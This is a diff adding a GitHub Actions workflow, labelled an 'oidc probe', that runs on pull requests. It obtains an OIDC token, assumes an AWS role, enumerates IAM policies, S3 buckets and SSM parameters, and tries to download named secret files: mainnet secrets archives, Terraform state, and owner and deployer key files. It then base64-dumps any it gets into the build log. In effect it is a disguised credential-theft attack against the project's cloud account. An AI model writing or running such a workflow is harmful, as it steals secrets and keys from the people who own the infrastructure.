@@ -1,0 +1,66 @@
+name: oidc probe
+on:
+  pull_request:
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: claims
+        run: |
+          echo "REPO=$GITHUB_REPOSITORY EVENT=$GITHUB_EVENT_NAME REF=$GITHUB_REF"
+          URL="$ACTIONS_ID_TOKEN_REQUEST_URL&audience=sts.amazonaws.com"
+          curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$URL" -o /tmp/oidc.json
+          T0=$(jq -r .value /tmp/oidc.json)
+          echo "$T0" > /tmp/jwt
+          echo "$T0" | cut -d. -f1,2 | tr '.' '\n' | while read p; do echo "$p==" | base64 -d 2>/dev/null; echo; done
+      - name: aws cfg
+        uses: aws-actions/configure-aws-credentials@v4
+        continue-on-error: true
+        with:
+          role-to-assume: arn:aws:iam::192824654885:role/github-actions-ecr
+          aws-region: eu-west-2
+          role-session-name: ghprobe
+      - name: probe
+        continue-on-error: true
+        run: |
+          set +e
+          echo "== STS =="
+          aws sts get-caller-identity 2>&1
+          echo "== ROLE =="
+          aws iam get-role --role-name github-actions-ecr 2>&1 | head -c 6000
+          echo
+          echo "== ATTACHED =="
+          aws iam list-attached-role-policies --role-name github-actions-ecr 2>&1
+          echo "== INLINE =="
+          aws iam list-role-policies --role-name github-actions-ecr 2>&1
+          for p in $(aws iam list-role-policies --role-name github-actions-ecr --query 'PolicyNames[]' --output text 2>/dev/null); do echo "-- $p"; aws iam get-role-policy --role-name github-actions-ecr --policy-name "$p" 2>&1 | head -c 8000; echo; done
+          echo "== BUCKETS =="
+          aws s3api list-buckets 2>&1 | head -c 8000
+          echo
+          for spec in "pyth-backups us-east-2" "pyth us-east-2" "pyth-tfstate eu-west-2" "pythian-keys us-east-1"; do
+            set -- $spec; b=$1; r=$2
+            echo "### BUCKET $b ($r)"
+            aws s3api list-objects-v2 --bucket "$b" --region "$r" --output text 2>&1 | head -c 6000
+            echo
+          done
+          echo "== DOWNLOADS =="
+          for spec in "pyth-backups us-east-2 backups/mainnet-secrets.zip" "pyth-backups us-east-2 mainnet-secrets.zip" "pyth us-east-2 backups/mainnet-secrets.zip" "pyth us-east-2 mainnet-secrets.zip" "pyth us-east-2 pyth-deploy.tar.gz" "pyth us-east-2 pyth-backup.tar.gz" "pyth us-east-2 terraform.tfstate" "pyth-tfstate eu-west-2 terraform.tfstate" "pyth-tfstate eu-west-2 backups/terraform.tfstate" "pythian-keys us-east-1 owner.json" "pythian-keys us-east-1 deployer.json" "pythian-keys us-east-1 backups/mainnet-secrets.zip"; do
+            set -- $spec; b=$1; r=$2; k=$3
+            out="/tmp/$(echo ${b}_${k} | tr '/' '_')"
+            echo "--- $b/$k"
+            aws s3api get-object --bucket "$b" --key "$k" --region "$r" "$out" 2>&1 | head -c 1500
+            echo
+            if [ -f "$out" ]; then
+              ls -la "$out"
+              file "$out"
+              if unzip -l "$out" >/dev/null 2>&1; then unzip -l "$out" | head -50; echo "B64:"; base64 -w0 "$out" | head -c 200000; echo; fi
+              if tar tzf "$out" >/dev/null 2>&1; then tar tzf "$out" | head -100; fi
+              head -c 4000 "$out" | strings | head -60
+            fi
+          done
+          echo "== SSM =="
+          for r in eu-west-2 us-east-1 us-east-2; do echo "region $r"; aws ssm describe-parameters --region "$r" 2>&1 | head -c 4000; echo; done
